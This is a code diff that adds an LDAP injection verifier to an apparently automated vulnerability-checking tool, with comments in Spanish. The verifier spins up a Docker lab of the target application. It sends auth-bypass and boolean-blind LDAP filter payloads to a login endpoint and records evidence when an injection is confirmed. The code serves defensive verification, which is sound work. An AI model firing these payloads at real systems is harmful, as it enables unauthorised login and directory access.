@@ -12479,6 +12479,177 @@ def verify_generic_nosql_injection(
 
 
 # ---------------------------------------------------------------------------
+# LDAP injection verifier
+# ---------------------------------------------------------------------------
+
+def verify_generic_ldap_injection(
+    source_dir: str,
+    endpoint: str,
+    http_method: str = "POST",
+    inject_param: str = "username",
+    confirm_string: str = "",
+    on_step: Optional[Callable[[str], None]] = None,
+    budget_s: float = 900.0,
+    dockerfile_body: str = "", extra_files: Optional[dict] = None,
+    extra_params: Optional[dict] = None,
+) -> WpVerifyResult:
+    """Verifica LDAP injection via payloads que rompen el filtro de busqueda LDAP.
+
+    Hasta este fix, "ldap-injection" tenia grounding estatico (find_ldap_injection_sinks)
+    y prompts LLM en cve_agent.py pero NINGUNA ruta de verificacion dinamica: el
+    veredicto quedaba fijado por el LLM sin confirmacion de laboratorio real, violando
+    la regla de que verified=True solo puede venir de dynamic_verify.verified=True.
+
+    Estrategia multi-fase (espejo de verify_generic_nosql_injection, adaptada al
+    lenguaje de filtros LDAP en vez de operadores Mongo):
+    1. Auth-bypass: wildcards/parentesis que cierran el filtro LDAP original e
+       inyectan una condicion OR siempre verdadera (p.ej. `*)(uid=*))(|(uid=*`).
+    2. Boolean-blind: comparacion de longitud/status entre una condicion que el
+       filtro LDAP evalua como TRUE (`*`) y una que evalua como FALSE (usuario
+       aleatorio inexistente), para servidores que no exponen diferencia en
+       auth-bypass directo pero si filtran resultados de busqueda.
+    Si la respuesta indica acceso concedido (confirm_string o status/longitud
+    distinta de la baseline con credenciales invalidas) -> CONFIRMED.
+    """
+    import json as _json
+
+    step = on_step or (lambda _m: None)
+    res = WpVerifyResult()
+    if not _docker_daemon_ok():
+        res.available = False
+        res.detail = "sin daemon Docker alcanzable"
+        res.limitations.append("verificacion dinamica NO intentada: sin daemon Docker")
+        return res
+
+    boot = _bootstrap_generic_lab(source_dir, step, res, budget_s,
+                                   dockerfile_body=dockerfile_body, extra_files=extra_files)
+    if boot is None:
+        return res
+    lab, base_url, container = boot
+    t0 = __import__("time").time()
+    try:
+        import time as _time_ldap
+        token_id = _token()
+        _extra = extra_params or {}
+
+        # Payloads clasicos de LDAP injection: cierran el filtro original
+        # (p.ej. "(&(uid=INPUT)(password=PASS))") e inyectan un OR siempre verdadero,
+        # o aprovechan wildcards para que el filtro matchee cualquier entrada.
+        auth_bypass_payloads = [
+            {inject_param: "*", "password": "*", **_extra},
+            {inject_param: "*)(uid=*))(|(uid=*", "password": "anything", **_extra},
+            {inject_param: "admin)(&)", "password": "anything", **_extra},
+            {inject_param: "*)(|(objectClass=*", "password": "anything", **_extra},
+            {inject_param: "admin)(|(password=*)", "password": "anything", **_extra},
+            {inject_param: "*)(&(password=*)(|(uid=*", "password": "anything", **_extra},
+        ]
+        # Extend with payload_kb LDAP variants, if available, same pattern as NoSQL.
+        try:
+            from .payload_kb import load_ldap_injection_payloads as _llip
+            for _p in _llip(field=inject_param):
+                _cand = {inject_param: _p, "password": "anything", **_extra}
+                if _cand not in auth_bypass_payloads:
+                    auth_bypass_payloads.append(_cand)
+        except Exception:
+            pass
+
+        def _send(payload_dict):
+            hdrs = {"Content-Type": "application/x-www-form-urlencoded"}
+            from urllib.parse import urlencode as _ue
+            body = _ue(payload_dict).encode()
+            st, _, body_bytes = _http_lab(
+                base_url, endpoint, http_method,
+                headers=hdrs, body=body, timeout=15.0)
+            return st, (body_bytes or b"").decode("utf-8", errors="replace")
+
+        # Control request with invalid credentials to establish baseline.
+        control_payload = {inject_param: f"nosuchuser_{token_id}", "password": "wrongpwd_xyz", **_extra}
+        st_ctrl, body_ctrl = _send(control_payload)
+        step(f"LDAP injection baseline (invalid creds): status={st_ctrl} len={len(body_ctrl)}")
+
+        # Phase 1: Auth-bypass via filter-breaking payloads.
+        for i, payload in enumerate(auth_bypass_payloads):
+            if _time_ldap.time() - t0 >= budget_s - 60:
+                break
+            step(f"LDAP injection (phase 1 — auth-bypass) payload {i+1}/{len(auth_bypass_payloads)}: "
+                 f"{_json.dumps(payload)[:80]}...")
+            st, body = _send(payload)
+            step(f"  respuesta: status={st} len={len(body)}")
+
+            confirmed = False
+            if confirm_string and confirm_string in body:
+                confirmed = True
+            elif not confirm_string and st in (200, 201, 202) and st_ctrl not in (200, 201, 202):
+                confirmed = True
+            elif not confirm_string and st in (200, 201, 202) and len(body) > len(body_ctrl) + 200:
+                confirmed = True
+
+            if confirmed:
+                res.verified = True
+                res.ok = True
+                res.evidence["ldap_technique"] = "auth-bypass"
+                res.evidence["winning_payload"] = payload
+                res.detail = (f"LDAP INJECTION CONFIRMADA (auth-bypass): "
+                              f"payload {_json.dumps(payload)!r} "
+                              f"produjo respuesta diferente (status={st}) en {endpoint}")
+                step(f"VERIFICADO: LDAP injection auth-bypass con payload {i+1}")
+                _add_exploit_evidence(
+                    res=res, method=http_method, url=base_url + endpoint,
+                    resp_or_body=body,
+                    highlight=confirm_string or body[:100],
+                    caption_es=(f"LDAP INJECTION CONFIRMADA: payload en campo "
+                                f"{inject_param!r} rompe el filtro LDAP y elude autenticacion."),
+                    caption_en=(f"LDAP INJECTION CONFIRMED: payload in field "
+                                f"{inject_param!r} breaks the LDAP filter and bypasses authentication."),
+                )
+                return res
+
+        # Phase 2: Boolean-blind — wildcard (TRUE) vs random nonexistent user (FALSE).
+        if _time_ldap.time() - t0 < budget_s - 60:
+            step("LDAP injection (phase 2 — boolean-blind wildcard)...")
+            try:
+                _true_payload = {inject_param: "*", "password": f"anything_{token_id}", **_extra}
+                _false_payload = {inject_param: f"nosuchuser2_{token_id}",
+                                   "password": f"anything_{token_id}", **_extra}
+                st_t, body_t = _send(_true_payload)
+                st_f, body_f = _send(_false_payload)
+                _len_diff = abs(len(body_t) - len(body_f))
+                if _len_diff >= 100 or (st_t != st_f):
+                    res.verified = True
+                    res.ok = True
+                    res.evidence["ldap_technique"] = "boolean-blind-wildcard"
+                    res.evidence["wildcard_len"] = len(body_t)
+                    res.evidence["nonexistent_len"] = len(body_f)
+                    res.detail = (f"LDAP INJECTION BLIND CONFIRMADA: wildcard '*' ({len(body_t)}B, "
+                                  f"HTTP {st_t}) vs usuario inexistente ({len(body_f)}B, HTTP {st_f}) — "
+                                  f"el filtro LDAP interpreta el wildcard del atacante")
+                    step(f"VERIFICADO: LDAP injection boolean-blind — diff {_len_diff}B, "
+                         f"st_t={st_t} st_f={st_f}")
+                    _add_exploit_evidence(
+                        res=res, method=http_method, url=base_url + endpoint,
+                        resp_or_body=body_t,
+                        highlight="*",
+                        caption_es="LDAP INJECTION BLIND: diferencial wildcard/inexistente confirma inyeccion.",
+                        caption_en="LDAP INJECTION BLIND: wildcard/nonexistent differential confirms injection.",
+                    )
+                    return res
+            except Exception:
+                pass
+
+        res.ok = True
+        res.detail = (f"LDAP injection no detectada: auth-bypass ({len(auth_bypass_payloads)} payloads) "
+                      f"y boolean-blind wildcard probados en {endpoint}, sin diferencial claro")
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado en verify_generic_ldap_injection: {e}"
+        return res
+    finally:
+        step("desmontando el laboratorio generico...")
+        if lab is not None:
+            lab.teardown()
+
+
+# ---------------------------------------------------------------------------
 # CSRF verifier
 # ---------------------------------------------------------------------------
 
